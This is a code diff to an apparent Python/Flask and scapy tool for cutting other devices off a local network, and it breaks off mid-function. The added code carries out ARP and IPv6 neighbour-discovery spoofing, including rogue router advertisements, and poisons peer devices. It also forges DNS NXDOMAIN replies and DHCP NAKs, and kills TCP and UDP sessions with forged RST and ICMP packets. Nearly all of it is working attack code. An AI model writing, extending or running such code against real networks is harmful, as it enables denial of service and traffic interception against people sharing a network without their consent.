@@ -1,12 +1,20 @@
 import os
+import re
 import sys
 import time
+import struct
 import signal
 import threading
+import subprocess
 import json
 import socket
 from flask import Flask, render_template, jsonify, request
-from scapy.all import ARP, Ether, srp, sendp, send, conf, IP, UDP, sr1, sniff, IPv6, ICMPv6ND_NA, ICMPv6ND_RA, ICMPv6NDOptDstLLAddr, DNS, DNSQR, DNSRR, BOOTP, DHCP
+from scapy.all import (
+    ARP, Ether, srp, sendp, send, conf, IP, UDP, TCP, ICMP, Raw, sr1, sniff,
+    IPv6, ICMPv6ND_NA, ICMPv6ND_RA, ICMPv6ND_NS, ICMPv6NDOptDstLLAddr,
+    ICMPv6NDOptSrcLLAddr, ICMPv6DestUnreach, DNS, DNSQR, DNSRR, BOOTP, DHCP,
+    get_if_hwaddr,
+)
 from scapy.layers.netbios import NBNSQueryRequest, NBNSNodeStatusResponse
 from scapy.layers.dhcp import *
 from flask_cors import CORS
@@ -122,82 +130,353 @@ VENDORS = {
 
 class ArpManager:
     def __init__(self):
-        self.gateway_ip = self._detect_gateway()
+        self.dns_thread = None
+        self.dhcp_thread = None
+        self.sniff_thread = None
+        self.ndp_thread = None
+        self.reset_thread = None
+        self.reset6_thread = None
         self.interface = conf.iface
+        self.lock = threading.RLock()
+        self.local_ip = self._detect_local_ip()
+        self.real_mac = self._get_interface_mac()
+        self.gateway_ip = self._detect_gateway()
         self.gateway_mac = self._get_mac(self.gateway_ip) if self.gateway_ip else None
-        self.active_targets = {} 
-        self.bandwidth_stats = {} # {ip: {"bytes": 0, "last_kbps": 0, "last_time": time.time()}}
+        self._detect_subnet()
+        self.gateway_ipv6 = self._detect_gateway_ipv6()
+        self.local_ipv6_ll = self._get_local_ipv6_ll()
+        self.active_targets = {}
+        self.known_macs = {}
+        self.bandwidth_stats = {}
         self.is_running = True
-        self.global_state = False # True = Everyone Cut
+        self.global_state = False
+        self.block_mode = "both"
         self.bw_lock = threading.Lock()
-        self.periodic_interval = None   # None = disabled, number = seconds between scans
-        self.periodic_thread = None     # Background scan thread reference
-        self.pulse_duration = None      # Pulse mode duration in seconds (None = disabled)
-        self.pulse_timer = None         # Timer object for pulse auto-stop
+        self._reset_times = {}
+        self.periodic_interval = None
+        self.periodic_thread = None
+        self.pulse_duration = None
+        self.pulse_timer = None
+        self._pulse_token = 0
         self._init_system()
-        
-        # Start Sniffing Thread (Bandwidth)
-        self.sniff_thread = threading.Thread(target=self._sniff_loop)
-        self.sniff_thread.daemon = True
-        self.sniff_thread.start()
-
-        # Start DNS Interceptor (Quantum Feature)
-        self.dns_thread = threading.Thread(target=self._dns_sniffer)
-        self.dns_thread.daemon = True
-        self.dns_thread.start()
-
-        # Start DHCP Interceptor (Quantum Feature)
-        self.dhcp_thread = threading.Thread(target=self._dhcp_killer)
-        self.dhcp_thread.daemon = True
-        self.dhcp_thread.start()
 
     def _init_system(self):
         self._toggle_ip_forwarding(enable=False)
+        self._start_sniffers()
+
+    def _start_sniffers(self):
+        sniffers = [
+            ("sniff_thread", self._sniff_loop),
+            ("dns_thread", self._dns_sniffer),
+            ("dhcp_thread", self._dhcp_killer),
+            ("ndp_thread", self._arp_responder),
+            ("reset_thread", self._session_killer),
+            ("reset6_thread", self._session_killer_v6),
+        ]
+        for attr, target in sniffers:
+            if getattr(self, attr) is None:
+                t = threading.Thread(target=target, daemon=True)
+                t.start()
+                setattr(self, attr, t)
+
+    def _detect_local_ip(self):
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        try:
+            s.connect(('10.255.255.255', 1))
+            return s.getsockname()[0]
+        except Exception:
+            return '127.0.0.1'
+        finally:
+            s.close()
+
+    def _get_interface_mac(self):
+        try:
+            mac = get_if_hwaddr(self.interface)
+            if mac and mac != "00:00:00:00:00:00":
+                return mac
+        except Exception:
+            pass
+        try:
+            with open(f"/sys/class/net/{self.interface}/address") as f:
+                return f.read().strip()
+        except Exception:
+            return "00:11:22:33:44:55"
 
     def _detect_gateway(self):
         try: return conf.route.route("0.0.0.0")[2]
-        except: return None
+        except Exception: return None
+
+    @staticmethod
+    def _ip_to_int(ip):
+        return struct.unpack("!I", socket.inet_aton(ip))[0]
+
+    def _detect_subnet(self):
+        self.network_int = None
+        self.netmask_int = None
+        self.prefix = 24
+        self._subnet_str = None
+
+        try:
+            with open("/proc/net/route") as f:
+                for line in f.readlines()[1:]:
+                    parts = line.split()
+                    if len(parts) < 8 or parts[0] != self.interface:
+                        continue
+                    try:
+                        dest = struct.pack("<I", int(parts[1], 16))
+                        mask = struct.pack("<I", int(parts[7], 16))
+                        dest_ip = socket.inet_ntoa(dest)
+                        mask_ip = socket.inet_ntoa(mask)
+                        mask = self._ip_to_int(mask_ip)
+                    except Exception:
+                        continue
+                    if mask == 0:
+                        continue
+                    if (self._ip_to_int(self.local_ip) & self._ip_to_int(mask_ip)) != (self._ip_to_int(dest_ip) & self._ip_to_int(mask_ip)):
+                        continue
+                    prefix = sum(bin(int(x)).count("1") for x in mask_ip.split("."))
+                    if prefix < 20:
+                        continue
+                    self.network_int = self._ip_to_int(dest_ip) & self._ip_to_int(mask_ip)
+                    self.netmask_int = self._ip_to_int(mask_ip)
+                    self.prefix = prefix
+                    self._subnet_str = f"{socket.inet_ntoa(struct.pack('!I', self.network_int))}/{prefix}"
+                    return
+        except Exception:
+            pass
+
+        anchor = self.gateway_ip or self.local_ip
+        if anchor and "." in anchor:
+            base = ".".join(anchor.split(".")[:-1]) + ".0"
+            self.network_int = self._ip_to_int(base)
+            self.netmask_int = 0xFFFFFF00
+            self.prefix = 24
+            self._subnet_str = f"{base}/24"
+
+    def _is_local_ip(self, ip):
+        if not ip or self.network_int is None:
+            return False
+        try:
+            val = self._ip_to_int(ip)
+        except Exception:
+            return False
+        return (val & self.netmask_int) == (self.network_int & self.netmask_int)
+
+    @staticmethod
+    def _mode_allows(mode, family):
+        return mode == "both" or mode == family
+
+    def set_block_mode(self, mode):
+        if mode not in ("ipv4", "ipv6", "both"):
+            return False, "Invalid mode. Use ipv4, ipv6, or both."
+        with self.lock:
+            self.block_mode = mode
+            targets = [(ip, info.get("mac")) for ip, info in self.active_targets.items()]
+        for ip, mac in targets:
+            if mac:
+                self._ensure_attack(ip, mac, mode)
+        return True, f"Blocking mode set to {mode}"
+
+    def _target_mode(self, ip=None, mac=None):
+        with self.lock:
+            if ip:
+                info = self.active_targets.get(ip)
+                if info and info.get("running"):
+                    return info.get("mode", self.block_mode)
+            if mac:
+                mac = mac.lower()
+                for info in self.active_targets.values():
+                    if info.get("running") and str(info.get("mac", "")).lower() == mac:
+                        return info.get("mode", self.block_mode)
+            if self.global_state:
+                return self.block_mode
+        return self.block_mode
+
+    def _is_blocked_ip(self, ip, family="ipv4"):
+        if not ip or ip in (self.gateway_ip, self.local_ip):
+            return False
+        if not self._is_local_ip(ip):
+            return False
+        with self.lock:
+            if self.global_state:
+                mode = self.block_mode
+                blocked = True
+            else:
+                info = self.active_targets.get(ip)
+                blocked = bool(info and info.get("running"))
+                mode = info.get("mode", self.block_mode) if info else self.block_mode
+        return blocked and self._mode_allows(mode, family)
+
+    def _is_attacking_device(self, ip):
+        if not ip or ip in (self.gateway_ip, self.local_ip):
+            return False
+        with self.lock:
+            if self.global_state:
+                return True
+            info = self.active_targets.get(ip)
+            return bool(info and info.get("running"))
+
+    def _mac_is_tracked(self, mac):
+        mac = (mac or "").lower()
+        with self.lock:
+            return any(
+                str(info.get("mac", "")).lower() == mac and info.get("running")
+                for info in self.active_targets.values()
+            )
+
+    def _is_blocked_mac(self, mac, family="ipv4"):
+        if not mac:
+            return False
+        mac = mac.lower()
+        if mac.startswith(("33:33", "ff:ff", "01:00:5e")):
+            return False
+        if mac in (self.real_mac.lower(), (self.gateway_mac or "").lower()):
+            return False
+        with self.lock:
+            if self.global_state:
+                mode = self.block_mode
+                blocked = True
+            else:
+                matched = None
+                for info in self.active_targets.values():
+                    if info.get("running") and str(info.get("mac", "")).lower() == mac:
+                        matched = info
+                        break
+                blocked = matched is not None
+                mode = matched.get("mode", self.block_mode) if matched else self.block_mode
+        return blocked and self._mode_allows(mode, family)
+
+    def _get_target_mac(self, ip):
+        with self.lock:
+            info = self.active_targets.get(ip)
+            if info and info.get("mac"):
+                return info["mac"]
+            return self.known_macs.get(ip)
+
+    def _detect_gateway_ipv6(self):
+        try:
+            out = subprocess.run(
+                ["ip", "-6", "route", "show", "default"],
+                capture_output=True, text=True, timeout=2
+            ).stdout
+            for line in out.splitlines():
+                m = re.search(r"via\s+(fe80::[0-9a-fA-F:]+)", line)
+                if m:
+                    return m.group(1)
+        except Exception:
+            pass
+        try:
+            out = subprocess.run(
+                ["ip", "-6", "neigh", "show", "dev", str(self.interface)],
+                capture_output=True, text=True, timeout=2
+            ).stdout
+            for line in out.splitlines():
+                if "fe80::" not in line:
+                    continue
+                ll = line.split()[0]
+                if (self.gateway_mac and self.gateway_mac.lower() in line.lower()) or "router" in line.lower():
+                    return ll
+        except Exception:
+            pass
+        try:
+            if self.gateway_mac:
+                b = [int(x, 16) for x in self.gateway_mac.split(":")]
+                b[0] ^= 0x02
+                return "fe80::%02x%02x:%02xff:fe%02x:%02x%02x" % (
+                    b[0], b[1], b[2], b[3], b[4], b[5]
+                )
+        except Exception:
+            pass
+        return None
+
+    def _get_local_ipv6_ll(self):
+        try:
+            out = subprocess.run(
+                ["ip", "-6", "addr", "show", "dev", str(self.interface), "scope", "link"],
+                capture_output=True, text=True, timeout=2
+            ).stdout
+            m = re.search(r"inet6\s+(fe80::[0-9a-fA-F:]+)/", out)
+            if m:
+                return m.group(1)
+        except Exception:
+            pass
+        try:
+            b = [int(x, 16) for x in self.real_mac.split(":")]
+            b[0] ^= 0x02
+            return "fe80::%02x%02x:%02xff:fe%02x:%02x%02x" % (
+                b[0], b[1], b[2], b[3], b[4], b[5]
+            )
+        except Exception:
+            return None
 
     def _toggle_ip_forwarding(self, enable=False):
         val = "1" if enable else "0"
-        try:
-            with open("/proc/sys/net/ipv4/ip_forward", "w") as f:
-                f.write(val)
-        except: pass
+        paths = [
+            "/proc/sys/net/ipv4/ip_forward",
+            "/proc/sys/net/ipv6/conf/all/forwarding",
+            f"/proc/sys/net/ipv6/conf/{self.interface}/forwarding",
+        ]
+        for path in paths:
+            try:
+                with open(path, "w") as f:
+                    f.write(val)
+            except Exception:
+                pass
 
     def _get_mac(self, ip):
-        ans, _ = srp(Ether(dst="ff:ff:ff:ff:ff:ff")/ARP(pdst=ip), timeout=2, verbose=False)
-        if ans: return ans[0][1].hwsrc
+        if not ip:
+            return None
+        try:
+            ans, _ = srp(Ether(dst="ff:ff:ff:ff:ff:ff")/ARP(pdst=ip), timeout=2, verbose=False)
+            if ans:
+                return ans[0][1].hwsrc
+        except Exception:
+            pass
         return None
 
     def _sniff_loop(self):
         """Sniff packets to calculate bandwidth per IP"""
         def packet_handler(pkt):
-            if pkt.haslayer(IP):
+            try:
+                if not pkt.haslayer(IP):
+                    return
                 src = pkt[IP].src
                 dst = pkt[IP].dst
+                if not (self._is_local_ip(src) or self._is_local_ip(dst)):
+                    return
                 size = len(pkt)
+                now = time.time()
                 with self.bw_lock:
-                    for ip in [src, dst]:
-                        if ip not in self.bandwidth_stats:
-                            self.bandwidth_stats[ip] = {"bytes": 0, "last_kbps": 0, "last_time": time.time()}
-                        self.bandwidth_stats[ip]["bytes"] += size
+                    for ip in (src, dst):
+                        entry = self.bandwidth_stats.get(ip)
+                        if entry is None:
+                            entry = {"bytes": 0, "last_kbps": 0, "last_time": now}
+                            self.bandwidth_stats[ip] = entry
+                        entry["bytes"] += size
+            except Exception:
+                pass
 
-        sniff(iface=self.interface, prn=packet_handler, store=0)
+        try:
+            sniff(iface=self.interface, filter="ip", prn=packet_handler, store=0)
+        except Exception:
+            try:
+                sniff(iface=self.interface, prn=packet_handler, store=0)
+            except Exception:
+                pass
 
     def get_bandwidth(self, ip):
+        now = time.time()
         with self.bw_lock:
             stats = self.bandwidth_stats.get(ip)
-            if not stats: return 0
-            
-        now = time.time()
-        elapsed = now - stats["last_time"]
-        if elapsed >= 1.0:
-            kbps = (stats["bytes"] * 8) / (elapsed * 1024) # kbps
-            stats["last_kbps"] = round(kbps, 2)
-            stats["bytes"] = 0
-            stats["last_time"] = now
-        return stats["last_kbps"]
+            if not stats:
+                return 0
+            elapsed = now - stats["last_time"]
+            if elapsed >= 1.0:
+                kbps = (stats["bytes"] * 8) / (elapsed * 1024)
+                stats["last_kbps"] = round(kbps, 2)
+                stats["bytes"] = 0
+                stats["last_time"] = now
+            return stats["last_kbps"]
 
     def _detect_icon(self, vendor, name):
         name = name.lower()
@@ -229,23 +508,34 @@ class ArpManager:
         return "Unknown Device"
 
     def scan(self):
-        if not self.gateway_ip: return []
-        ip_range = ".".join(self.gateway_ip.split(".")[:-1]) + ".0/24"
-        
-        # Rapid ARP Scan
-        ans, _ = srp(Ether(dst="ff:ff:ff:ff:ff:ff")/ARP(pdst=ip_range), timeout=2, verbose=False)
-        
-        db = load_db()["devices"]
+        if not self.gateway_ip:
+            return []
+        ip_range = self._subnet_str or (".".join(self.gateway_ip.split(".")[:-1]) + ".0/24")
+
+        try:
+            ans, _ = srp(
+                Ether(dst="ff:ff:ff:ff:ff:ff")/ARP(pdst=ip_range),
+                timeout=2, retry=1, verbose=False, iface=self.interface
+            )
+        except Exception:
+            ans = []
+
+        db = load_db().get("devices", {})
         devices = []
+        seen = set()
         for _, rec in ans:
             ip = rec.psrc
             mac = rec.hwsrc
-            if ip == self.gateway_ip: continue
-            
+            if ip == self.gateway_ip or ip in seen:
+                continue
+            seen.add(ip)
+            with self.lock:
+                self.known_macs[ip] = mac
+
             # Lookup Vendor
             oui = mac.upper()[:8]
             vendor = VENDORS.get(oui, "Unknown Vendor")
-            
+
             # If still unknown, check for Randomized MAC pattern
             if vendor == "Unknown Vendor" and oui[1] in '26AE':
                 vendor = "Randomized (Private) MAC"
@@ -260,115 +550,523 @@ class ArpManager:
             name = saved_info.get("name") or self._get_hostname(ip)
             icon = saved_info.get("icon") or self._detect_icon(vendor, name)
             
-            is_attacking = (ip in self.active_targets and self.active_targets[ip]["running"]) or self.global_state
-            
+            is_attacking = self._is_attacking_device(ip)
+            with self.lock:
+                info = self.active_targets.get(ip)
+                dev_mode = info.get("mode", self.block_mode) if info else self.block_mode
+
             devices.append({
-                "ip": ip, "mac": mac, "vendor": vendor, 
+                "ip": ip, "mac": mac, "vendor": vendor,
                 "name": name, "icon": icon,
                 "attacking": is_attacking,
+                "mode": dev_mode,
                 "bandwidth": self.get_bandwidth(ip)
             })
         return devices
 
-    def _spoof_loop(self, ip, mac):
+    def _spoof_loop(self, ip, mac, mode="both"):
         self._toggle_ip_forwarding(enable=False)
-        
-        # Get the interface's real MAC address
-        import subprocess
-        try:
-            result = subprocess.run(['get_if_hwaddr', conf.iface], capture_output=True, text=True)
-            real_mac = result.stdout.strip()
-        except:
-            # Fallback MAC if command fails
-            real_mac = '00:11:22:33:44:55'
-        
-        pkt_target = Ether(dst=mac)/ARP(op=2, pdst=ip, hwdst=mac, psrc=self.gateway_ip, hwsrc=real_mac)
-        pkt_gateway = Ether(dst=self.gateway_mac)/ARP(op=2, pdst=self.gateway_ip, hwdst=self.gateway_mac, psrc=ip, hwsrc=real_mac)
-        
-        # IPv6 Neighbor Discovery using real MAC
-        ipv6_gw = "fe80::1"
-        pkt_v6_na = IPv6(dst="ff02::1")/ICMPv6ND_NA(tgt=ipv6_gw, R=1, S=1, O=1)/ICMPv6NDOptDstLLAddr(lladdr=real_mac)
-        
-        # RA Attack: IPv6 Router Advertisement using real MAC
-        pkt_v6_ra = IPv6(dst=mac)/ICMPv6ND_RA(chlim=255, M=0, O=0, routerlifetime=1800, prf='High')/ICMPv6NDOptDstLLAddr(lladdr=real_mac)
-        
-        while self.active_targets.get(ip, {}).get("running", False):
+        real_mac = self.real_mac
+        use_v4 = self._mode_allows(mode, "ipv4")
+        use_v6 = self._mode_allows(mode, "ipv6")
+
+        v4_packets = []
+        if use_v4:
+            v4_packets = [
+                Ether(dst=mac, src=real_mac)/ARP(
+                    op=2, pdst=ip, hwdst=mac, psrc=self.gateway_ip, hwsrc=real_mac
+                ),
+                Ether(dst=self.gateway_mac, src=real_mac)/ARP(
+                    op=2, pdst=self.gateway_ip, hwdst=self.gateway_mac, psrc=ip, hwsrc=real_mac
+                ),
+            ]
+
+        v6_packets = []
+        if use_v6:
+            if self.gateway_ipv6:
+                v6_packets.append(
+                    Ether(dst=mac, src=real_mac)/IPv6(src=self.gateway_ipv6, dst="ff02::1")/
+                    ICMPv6ND_NA(tgt=self.gateway_ipv6, R=1, S=1, O=1)/
+                    ICMPv6NDOptDstLLAddr(lladdr=real_mac)
+                )
+                v6_packets.append(
+                    Ether(dst=mac, src=real_mac)/IPv6(src=self.gateway_ipv6, dst="ff02::1")/
+                    ICMPv6ND_RA(chlim=255, M=0, O=0, routerlifetime=0, prf='High')/
+                    ICMPv6NDOptSrcLLAddr(lladdr=real_mac)
+                )
+            if self.local_ipv6_ll:
+                v6_packets.append(
+                    Ether(dst=mac, src=real_mac)/IPv6(src=self.local_ipv6_ll, dst="ff02::1")/
+                    ICMPv6ND_RA(chlim=255, M=0, O=0, routerlifetime=1800, prf='High')/
+                    ICMPv6NDOptSrcLLAddr(lladdr=real_mac)
+                )
+
+        iteration = 0
+        peers = []
+        while True:
+            with self.lock:
+                info = self.active_targets.get(ip)
+                if not info or not info.get("running"):
+                    break
+                if str(info.get("mac", "")).lower() != mac.lower():
+                    break
+                if info.get("mode", "both") != mode:
+                    break
+                if use_v4 and iteration % 5 == 0:
+                    peers = [
+                        (pip, pmac) for pip, pmac in self.known_macs.items()
+                        if pip not in (ip, self.gateway_ip, self.local_ip)
+                        and pmac and pmac.lower() != mac.lower()
+                    ]
+            iteration += 1
             try:
-                sendp(pkt_target, verbose=False)
-                sendp(pkt_gateway, verbose=False)
-                sendp(pkt_v6_na, verbose=False)
-                sendp(pkt_v6_ra, verbose=False) # The IPv6 Router Advertisement
-                time.sleep(0.7)
-            except:
-                break
+                if use_v4:
+                    for pkt in v4_packets:
+                        sendp(pkt, count=2, inter=0.005, verbose=False)
+                if use_v6:
+                    for pkt in v6_packets:
+                        sendp(pkt, verbose=False)
+                if use_v4 and iteration % 5 == 1:
+                    for pip, pmac in peers:
+                        try:
+                            sendp(Ether(dst=mac, src=real_mac)/ARP(
+                                op=2, pdst=ip, hwdst=mac, psrc=pip, hwsrc=real_mac
+                            ), verbose=False)
+                            sendp(Ether(dst=pmac, src=real_mac)/ARP(
+                                op=2, pdst=pip, hwdst=pmac, psrc=ip, hwsrc=real_mac
+                            ), verbose=False)
+                        except Exception:
+                            pass
+                time.sleep(0.3)
+            except Exception:
+                time.sleep(0.1)
 
     def _dns_sniffer(self):
-        """SNIFFS for DNS queries and blocks them for active targets"""
+        """Return NXDOMAIN for DNS queries from blocked devices."""
         def process_dns(pkt):
-            if not pkt.haslayer(DNS) or pkt[DNS].qr == 0: # Is a query
+            try:
+                if not pkt.haslayer(DNS) or not pkt.haslayer(IP) or pkt[DNS].qr != 0:
+                    return
                 target_ip = pkt[IP].src
-                if target_ip in self.active_targets:
-                    # Send NXDOMAIN (Domain Not Found)
-                    resp = IP(dst=target_ip, src=pkt[IP].dst)/\
-                           UDP(dport=pkt[UDP].sport, sport=53)/\
-                           DNS(id=pkt[DNS].id, qr=1, aa=1, rcode=3, qd=pkt[DNS].qd)
-                    send(resp, verbose=False)
+                if not self._is_blocked_ip(target_ip):
+                    return
+                target_mac = self._get_target_mac(target_ip) or pkt[Ether].src
+                resp = Ether(dst=target_mac, src=self.real_mac)/\
+                       IP(src=pkt[IP].dst, dst=target_ip)/\
+                       UDP(dport=pkt[UDP].sport, sport=53)/\
+                       DNS(id=pkt[DNS].id, qr=1, aa=1, rcode=3, qd=pkt[DNS].qd)
+                sendp(resp, count=2, verbose=False)
+            except Exception:
+                pass
 
-        sniff(filter="udp port 53", prn=process_dns, store=0)
+        try:
+            sniff(filter="udp port 53", prn=process_dns, store=0, iface=self.interface)
+        except Exception:
+            pass
 
     def _dhcp_killer(self):
-        """Blocks target devices from obtaining IP addresses via DHCP NAK"""
+        """Blocks blocked devices from obtaining IP addresses via DHCP NAK."""
         def process_dhcp(pkt):
-            if not pkt.haslayer(DHCP): return
-            msg_type = [x[1] for x in pkt[DHCP].options if x[0] == 'message-type'][0]
-            if msg_type not in [1, 3]: return # Only DISCOVER or REQUEST
-            target_mac = pkt[Ether].src
-            # Block target devices by sending NAK (reject their IP request)
-            if any(tmac == target_mac for tmac in self.active_targets):
-                nak = Ether(dst=target_mac)/IP(src=self.gateway_ip, dst="255.255.255.255")/\
-                      UDP(sport=67, dport=68)/BOOTP(op=2, yiaddr="0.0.0.0", siaddr="0.0.0.0", chaddr=pkt[BOOTP].chaddr)/\
-                      DHCP(options=[("message-type", "nak"), ("server_id", self.gateway_ip), "end"])
-                sendp(nak, verbose=False)
+            try:
+                if not pkt.haslayer(DHCP) or not pkt.haslayer(BOOTP):
+                    return
+                msg_type = None
+                for opt in pkt[DHCP].options:
+                    if isinstance(opt, tuple) and len(opt) >= 2 and opt[0] == "message-type":
+                        msg_type = opt[1]
+                        break
+                if msg_type not in [1, 3]:
+                    return
+                target_mac = pkt[Ether].src
+                if not self._is_blocked_mac(target_mac):
+                    return
+                nak = Ether(dst=target_mac, src=self.real_mac)/\
+                      IP(src=self.gateway_ip, dst="255.255.255.255")/\
+                      UDP(sport=67, dport=68)/\
+                      BOOTP(op=2, xid=pkt[BOOTP].xid, yiaddr="0.0.0.0",
+                            siaddr="0.0.0.0", chaddr=pkt[BOOTP].chaddr)/\
+                      DHCP(options=[("message-type", "nak"),
+                                    ("server_id", self.gateway_ip), "end"])
+                sendp(nak, count=2, verbose=False)
+            except Exception:
+                pass
 
-        sniff(filter="udp port 67 or 68", prn=process_dhcp, store=0)
+        try:
+            sniff(filter="udp port 67 or 68", prn=process_dhcp, store=0, iface=self.interface)
+        except Exception:
+            pass
 
-    def toggle_attack(self, ip, mac, state):
+    def _arp_responder(self):
+        """Answer ARP/NDP requests for blocked devices to keep poisoning persistent."""
+        def handle(pkt):
+            try:
+                if pkt.haslayer(ARP):
+                    arp = pkt[ARP]
+                    if arp.op != 1:
+                        return
+                    requester_ip = arp.psrc
+                    requester_mac = pkt[Ether].src if pkt.haslayer(Ether) else arp.hwsrc
+                    if arp.pdst == self.gateway_ip and self._is_blocked_ip(requester_ip):
+                        reply = Ether(dst=requester_mac, src=self.real_mac)/ARP(
+                            op=2, psrc=self.gateway_ip, hwsrc=self.real_mac,
+                            pdst=requester_ip, hwdst=requester_mac
+                        )
+                        sendp(reply, verbose=False)
+                    elif self._is_blocked_ip(arp.pdst):
+                        reply = Ether(dst=requester_mac, src=self.real_mac)/ARP(
+                            op=2, psrc=arp.pdst, hwsrc=self.real_mac,
+                            pdst=requester_ip, hwdst=requester_mac
+                        )
+                        sendp(reply, verbose=False)
+                elif pkt.haslayer(ICMPv6ND_NS) and pkt.haslayer(IPv6) and self.gateway_ipv6:
+                    ns = pkt[ICMPv6ND_NS]
+                    requester_mac = pkt[Ether].src
+                    if ns.tgt == self.gateway_ipv6 and self._is_blocked_mac(requester_mac):
+                        na = Ether(dst=requester_mac, src=self.real_mac)/\
+                             IPv6(src=self.gateway_ipv6, dst=pkt[IPv6].src)/\
+                             ICMPv6ND_NA(tgt=self.gateway_ipv6, R=1, S=1, O=1)/\
+                             ICMPv6NDOptDstLLAddr(lladdr=self.real_mac)
+                        sendp(na, verbose=False)
+            except Exception:
+                pass
+
+        try:
+            sniff(filter="arp or icmp6", prn=handle, store=0, iface=self.interface)
+        except Exception:
+            try:
+                sniff(filter="arp", prn=handle, store=0, iface=self.interface)
+            except Exception:
+                pass
+
+    def _should_send_reset(self, key, interval=0.5):
+        now = time.time()
+        with self.lock:
+            last = self._reset_times.get(key, 0)
+            if now - last < interval:
+                return False
+            self._reset_times[key] = now
+            if len(self._reset_times) > 4096:
+                cutoff = now - 10
+                self._reset_times = {k: v for k, v in self._reset_times.items() if v > cutoff}
+        return True
+
+    def _session_killer(self):
+        """Tear down active TCP/UDP sessions of blocked devices with RST/ICMP."""
+        def handle(pkt):
+            try:
+                if not pkt.haslayer(IP) or not pkt.haslayer(Ether):
+                    return
+                src = pkt[IP].src
+                dst = pkt[IP].dst
+                target_ip = None
+                if self._is_blocked_ip(src):
+                    target_ip = src
+                elif self._is_blocked_ip(dst):
+                    target_ip = dst
+                if not target_ip or self.local_ip in (src, dst):
+                    return
+                mac = self._get_target_mac(target_ip)
+                if not mac:
+                    return
+
+                if pkt.haslayer(TCP):
+                    t = pkt[TCP]
+                    flags = int(t.flags)
+                    if flags & 0x04:
+                        return
+                    if not self._should_send_reset((target_ip, src, dst, t.sport, t.dport), 0.5):
+                        return
+                    if src == target_ip:
+                        if flags & 0x02:
+                            rst = Ether(dst=mac, src=self.real_mac)/\
+                                  IP(src=dst, dst=target_ip)/\
+                                  TCP(sport=t.dport, dport=t.sport, flags="RA",
+                                      seq=0, ack=t.seq + 1)
+                        else:
+                            seq = t.ack if (flags & 0x10) else 0
+                            rst = Ether(dst=mac, src=self.real_mac)/\
+                                  IP(src=dst, dst=target_ip)/\
+                                  TCP(sport=t.dport, dport=t.sport, flags="R", seq=seq)
+                        sendp(rst, verbose=False)
+                        if dst != self.gateway_ip:
+                            out_mac = self._get_target_mac(dst) or self.gateway_mac
+                            if out_mac:
+                                hdr_len = (t.dataofs * 4) if t.dataofs else 20
+                                payload_len = len(bytes(t.payload))
+                                if flags & 0x02:
+                                    rst2 = Ether(dst=out_mac, src=self.real_mac)/\
+                                           IP(src=target_ip, dst=dst)/\
+                                           TCP(sport=t.sport, dport=t.dport, flags="RA",
+                                               seq=0, ack=t.seq + 1)
+                                else:
+                                    rst2 = Ether(dst=out_mac, src=self.real_mac)/\
+                                           IP(src=target_ip, dst=dst)/\
+                                           TCP(sport=t.sport, dport=t.dport, flags="R",
+                                               seq=t.seq + hdr_len + payload_len)
+                                sendp(rst2, verbose=False)
+                    else:
+                        flags = int(t.flags)
+                        if flags & 0x02:
+                            seq = t.seq + 1
+                        else:
+                            seq = t.seq + ((t.dataofs * 4) if t.dataofs else 20) + len(bytes(t.payload))
+                        rst = Ether(dst=mac, src=self.real_mac)/\
+                              IP(src=src, dst=target_ip)/\
+                              TCP(sport=t.sport, dport=t.dport, flags="R", seq=seq)
+                        sendp(rst, verbose=False)
+                elif pkt.haslayer(UDP):
+                    if src != target_ip:
+                        return
+                    u = pkt[UDP]
+                    if (u.dport == 53 or u.sport == 53 or
+                            u.dport in (67, 68) or u.sport in (67, 68)):
+                        return
+                    if not self._should_send_reset((target_ip, src, dst, u.sport, u.dport), 0.3):
+                        return
+                    quote = bytes(pkt[IP])[:28]
+                    icmp = Ether(dst=mac, src=self.real_mac)/\
+                           IP(src=self.gateway_ip or dst, dst=target_ip)/\
+                           ICMP(type=3, code=3)/Raw(load=quote)
+                    sendp(icmp, verbose=False)
+            except Exception:
+                pass
+
+        try:
+            sniff(filter="ip and (tcp or udp)", prn=handle, store=0, iface=self.interface)
+        except Exception:
+            pass
+
+    def _session_killer_v6(self):
+        """Tear down IPv6 TCP/UDP sessions of blocked devices."""
+        def handle(pkt):
+            try:
+                if not pkt.haslayer(IPv6) or not pkt.haslayer(Ether):
+                    return
+                if not (pkt.haslayer(TCP) or pkt.haslayer(UDP)):
+                    return
+                eth = pkt[Ether]
+                src_mac = eth.src.lower()
+                dst_mac = eth.dst.lower()
+                target_mac = None
+                outbound = False
+                if self._is_blocked_mac(src_mac, family="ipv6"):
+                    target_mac = src_mac
+                    outbound = True
+                elif self._is_blocked_mac(dst_mac, family="ipv6"):
+                    target_mac = dst_mac
+                if not target_mac:
+                    return
+                src = pkt[IPv6].src
+                dst = pkt[IPv6].dst
+
+                if pkt.haslayer(TCP):
+                    t = pkt[TCP]
+                    flags = int(t.flags)
+                    if flags & 0x04:
+                        return
+                    key = ("6", target_mac, src, dst, t.sport, t.dport)
+                    if not self._should_send_reset(key, 0.5):
+                        return
+                    if outbound:
+                        if flags & 0x02:
+                            rst = Ether(dst=target_mac, src=self.real_mac)/\
+                                  IPv6(src=dst, dst=src)/\
+                                  TCP(sport=t.dport, dport=t.sport, flags="RA",
+                                      seq=0, ack=t.seq + 1)
+                        else:
+                            seq = t.ack if (flags & 0x10) else 0
+                            rst = Ether(dst=target_mac, src=self.real_mac)/\
+                                  IPv6(src=dst, dst=src)/\
+                                  TCP(sport=t.dport, dport=t.sport, flags="R", seq=seq)
+                    else:
+                        if flags & 0x02:
+                            seq = t.seq + 1
+                        else:
+                            seq = t.seq + ((t.dataofs * 4) if t.dataofs else 20) + len(bytes(t.payload))
+                        rst = Ether(dst=target_mac, src=self.real_mac)/\
+                              IPv6(src=src, dst=dst)/\
+                              TCP(sport=t.sport, dport=t.dport, flags="R", seq=seq)
+                    sendp(rst, verbose=False)
+                elif pkt.haslayer(UDP):
+                    if not outbound:
+                        return
+                    u = pkt[UDP]
+                    key = ("6", target_mac, src, dst, u.sport, u.dport)
+                    if not self._should_send_reset(key, 0.3):
+                        return
+                    quote = bytes(pkt[IPv6])[:1232]
+                    icmp = Ether(dst=target_mac, src=self.real_mac)/\
+                           IPv6(src=dst, dst=src)/\
+                           ICMPv6DestUnreach(code=4)/Raw(load=quote)
+                    sendp(icmp, verbose=False)
+            except Exception:
+                pass
+
+        try:
+            sniff(filter="ip6 and (tcp or udp)", prn=handle, store=0, iface=self.interface)
+        except Exception:
+            pass
+
+    def _ensure_attack(self, ip, mac, mode=None):
+        if not ip or not mac or ip in (self.gateway_ip, self.local_ip):
+            return False
+        with self.lock:
